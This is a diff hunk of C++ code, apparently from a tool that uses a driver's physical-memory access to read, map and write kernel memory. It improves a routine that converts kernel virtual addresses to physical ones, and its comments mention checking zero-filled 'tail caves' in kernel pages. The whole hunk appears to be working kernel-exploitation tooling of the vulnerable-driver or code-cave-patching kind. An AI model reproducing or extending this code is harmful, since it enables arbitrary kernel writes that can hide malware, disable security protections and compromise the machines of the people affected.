@@ -158,18 +158,21 @@ static bool KPhysWriteVerify(HANDLE dev, uint64_t pa, const void* data, uint32_t
     std::vector<uint8_t> back(len); if (!KPhysRead(dev, pa, back.data(), len)) return false;
     return memcmp(back.data(), data, len) == 0;
 }
-// VA -> PA using the driver's MmGetPhysicalAddress low-32 result, validated against KRead bytes (tries 4GB wraps).
+// VA -> PA using the driver's MmGetPhysicalAddress low-32 result, validated against KRead bytes at the PAGE START
+// (unique code/data bytes; comparing only the target offset is unreliable for zero-filled tail caves) plus the target bytes.
 static bool KVirtToPhys(HANDLE dev, uint64_t va, uint64_t& paOut) {
     uint32_t lo = 0; if (!KGetPhysLow(dev, va, lo)) return false;
-    uint8_t want[16] = {}; if (!KRead(dev, va, want, sizeof(want))) return false;
+    uint64_t pageVa = va & ~0xFFFULL; uint32_t pageOff = (uint32_t)(va & 0xFFF);
+    uint8_t wantHead[48] = {}; if (!KRead(dev, pageVa, wantHead, sizeof(wantHead))) return false;
+    uint8_t wantOff[16] = {}; if (!KRead(dev, va, wantOff, sizeof(wantOff))) return false;
     unsigned long long kb = 0; uint64_t maxHi = 1;
     if (!GetPhysicallyInstalledSystemMemory(&kb) || kb < 262144ULL) kb = 8ULL * 1024 * 1024;
     maxHi = ((uint64_t)kb * 1024ULL + (4ULL << 30) - 1) >> 32; if (maxHi > 16) maxHi = 16;
-    uint64_t pageOff = va & 0xFFF;
     for (uint64_t hi = 0; hi <= maxHi; hi++) {
         uint64_t cand = (hi << 32) | lo; uint64_t pg = cand & ~0xFFFULL;
         DWORD me = 0; uint64_t mv = MapPhys(dev, pg, 0x1000, me); if (!mv) continue;
-        bool eq = memcmp((const void*)(uintptr_t)(mv + pageOff), want, sizeof(want)) == 0;
+        bool eq = memcmp((const void*)(uintptr_t)mv, wantHead, sizeof(wantHead)) == 0 &&
+                  memcmp((const void*)(uintptr_t)(mv + pageOff), wantOff, sizeof(wantOff)) == 0;
         UnmapPhys(dev, mv);
         if (eq) { paOut = cand; return true; }
     }
